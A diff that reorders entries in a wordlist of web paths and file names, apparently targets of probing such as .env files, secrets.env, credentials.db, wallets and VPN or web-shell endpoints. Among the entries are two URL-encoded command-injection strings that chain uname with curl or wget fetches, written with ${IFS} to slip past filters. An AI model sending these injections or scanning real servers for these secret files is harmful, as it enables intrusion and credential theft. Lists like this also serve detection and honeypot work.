@@ -188,10 +188,10 @@ store
 open
 parameters.yml
 .env.live
+aaa9
 remote
 sh
 web.config
-aaa9
 back
 bot
 secrets.env
@@ -281,11 +281,11 @@ twilio.env
 build
 logon.html
 config.py
+aab8
 users
 workflows
 .env.default
 .env_sample
-aab8
 wp-json
 database.php
 json
@@ -1012,6 +1012,7 @@ composer
 config.toml
 config.xml
 confluence
+connect.cgi
 credentials.db
 custom
 design
@@ -1066,6 +1067,7 @@ two-factor-challenge
 usr
 utils
 verify
+vpnsvc
 zabbix
 $%28uname$%7BIFS%7D-n%29%7C%7Ccurl$%7BIFS%7D-fsSL$%7BIFS%7D-m$%7BIFS%7D4$%7BIFS%7Dhttp:
 $%28uname$%7BIFS%7D-n%29%7C%7Cwget$%7BIFS%7D-qO-$%7BIFS%7D-T$%7BIFS%7D4$%7BIFS%7Dhttp:
@@ -1191,7 +1193,6 @@ compose.yaml
 config.dev.json
 config.development.json
 config.prod.json
-connect.cgi
 contact-form-7
 controller
 credentials.env
@@ -1355,7 +1356,6 @@ values.yaml
 versa
 vip
 vod_installer
-vpnsvc
 vpntunnel
 wallets
 web_shell_cmd.gch
